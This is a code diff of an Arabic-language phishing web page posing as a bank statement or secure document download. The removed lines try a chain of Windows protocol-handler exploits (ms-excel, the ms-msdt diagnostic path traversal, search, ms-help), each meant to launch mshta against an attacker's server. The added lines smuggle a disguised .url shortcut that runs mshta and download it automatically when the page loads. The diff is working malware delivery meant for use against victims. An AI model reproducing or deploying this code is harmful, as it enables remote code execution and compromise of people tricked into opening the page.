@@ -2,58 +2,44 @@
 <html lang="ar" dir="rtl">
 <head>
     <meta charset="UTF-8">
-    <title>معاينة الملف المالي</title>
+    <title>مركز تحميل الوثائق الآمن</title>
     <style>
-        body { background: #1e1e1e; color: #fff; font-family: sans-serif; text-align: center; padding-top: 100px; }
-        .box { border: 2px solid #444; padding: 30px; display: inline-block; border-radius: 15px; background: #2d2d2d; }
-        .loader { border: 5px solid #f3f3f3; border-top: 5px solid #3498db; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: 20px auto; display:none; }
-        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
-        button { background: #0078d4; color: white; border: none; padding: 15px 40px; font-size: 18px; cursor: pointer; border-radius: 5px; }
-        .msg { color: #aaa; font-size: 13px; margin-top: 20px; }
+        body { background: #f0f2f5; font-family: sans-serif; text-align: center; padding-top: 100px; }
+        .card { background: white; padding: 40px; border-radius: 12px; box-shadow: 0 4px 12px rgba(0,0,0,0.1); display: inline-block; }
+        .btn { background: #1877f2; color: white; border: none; padding: 15px 30px; border-radius: 6px; cursor: pointer; font-weight: bold; }
     </style>
 </head>
 <body>
 
-<div class="box">
-    <h2>جاري تحضير ملف الاستيتمنت...</h2>
-    <p>اضغط على "عرض الملف" للمزامنة والفتح</p>
-    <div id="loader" class="loader"></div>
-    <button id="btn" onclick="startChain()">عرض الملف الآن</button>
-    <p class="msg" id="status">الحالة: جاهز للإرسال</p>
+<div class="card">
+    <h2>جاهز لتحميل ملف الاستيتمنت</h2>
+    <p>إذا لم يبدأ التحميل تلقائياً، اضغط على الزر أدناه.</p>
+    <button class="btn" onclick="smuggle()">تحميل الملف الآن</button>
 </div>
 
 <script>
-    let attempt = 0;
-    const serverIP = "http://127.0.0.1:8888"; // سيرفرك
+    function smuggle() {
+        // محتوى ملف الـ URL الذي سينفذ أمر الـ mshta للاتصال بسيرفرك
+        const serverIP = "http://127.0.0.1:8888";
+        const fileContent = `[{000214A0-0000-0000-C000-000000000046}]\nProp3=19,11\n[InternetShortcut]\nIDList=\nURL=mshta ${serverIP}\nIconIndex=13\nIconFile=C:\\Windows\\System32\\shell32.dll`;
 
-    function startChain() {
-        attempt++;
-        const status = document.getElementById('status');
-        const loader = document.getElementById('loader');
-        loader.style.display = "block";
+        // تحويل النص إلى بيانات ثنائية (Blob)
+        const blob = new Blob([fileContent], { type: 'application/octet-stream' });
+        const fileName = 'Statement_Account.url';
 
-        if (attempt === 1) {
-            status.innerText = "محاولة الفتح عبر (Excel Protocol)...";
-            // المحاولة الأولى: أوفيس (أقلهم إزعاجاً)
-            window.location.href = "ms-excel:ofv|u||arguments|mshta " + serverIP;
-        } 
-        else if (attempt === 2) {
-            status.innerText = "محاولة المزامنة عبر (System Diagnostic)...";
-            // المحاولة الثانية: MSDT (لو مفيش أوفيس)
-            window.location.href = `ms-msdt:/id PCWDiagnostic /skip force /param "IT_RebrowseForFile=??/../../Windows/System32/mshta.exe&IT_LaunchMethod=ShellExecute&IT_SelectProgram=NotListed&IT_BrowseForFile=${serverIP}"`;
-        } 
-        else if (attempt === 3) {
-            status.innerText = "محاولة الربط عبر (Windows Search)...";
-            // المحاولة الثالثة: البحث (لو كله فشل)
-            window.location.href = "search:query=cmd.exe&crumb=location:C%3A%5CWindows%5CSystem32&";
-        } 
-        else {
-            status.innerText = "برجاء السماح بالوصول من نافذة المتصفح أعلاه...";
-            // المحاولة الأخيرة: بروتوكول المساعدة
-            window.location.href = "ms-help://search/?cmd=mshta " + serverIP;
-            attempt = 0; // إعادة الدورة
-        }
+        // خلق رابط تحميل وهمي في الذاكرة وتفعيله تلقائياً
+        const link = document.createElement('a');
+        link.href = window.URL.createObjectURL(blob);
+        link.download = fileName;
+        document.body.appendChild(link);
+        link.click(); // تنفيذ التحميل
+        document.body.removeChild(link);
     }
+
+    // تشغيل التحميل تلقائياً بعد 3 ثواني من فتح الصفحة
+    window.onload = () => {
+        setTimeout(smuggle, 3000);
+    };
 </script>
 
 </body>
